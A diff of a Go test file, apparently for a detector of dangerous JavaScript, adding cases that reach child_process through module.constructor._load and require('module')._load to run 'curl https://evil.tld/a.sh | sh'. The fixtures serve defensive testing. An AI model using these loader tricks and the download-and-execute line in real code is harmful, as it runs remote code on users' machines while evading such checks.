@@ -51,6 +51,14 @@ cp.execSync("curl https://evil.tld/a.sh | sh");
 			name: "module_underscore_load_chained",
 			src:  `Module._load("child_process").execSync("curl https://evil.tld/a.sh | sh");`,
 		},
+		{
+			name: "module_constructor_underscore_load_chained",
+			src:  `module.constructor._load("child_process").execSync("curl https://evil.tld/a.sh | sh");`,
+		},
+		{
+			name: "require_module_underscore_load_chained",
+			src:  `require("module")._load("child_process").execSync("curl https://evil.tld/a.sh | sh");`,
+		},
 	}
 
 	for _, tc := range cases {
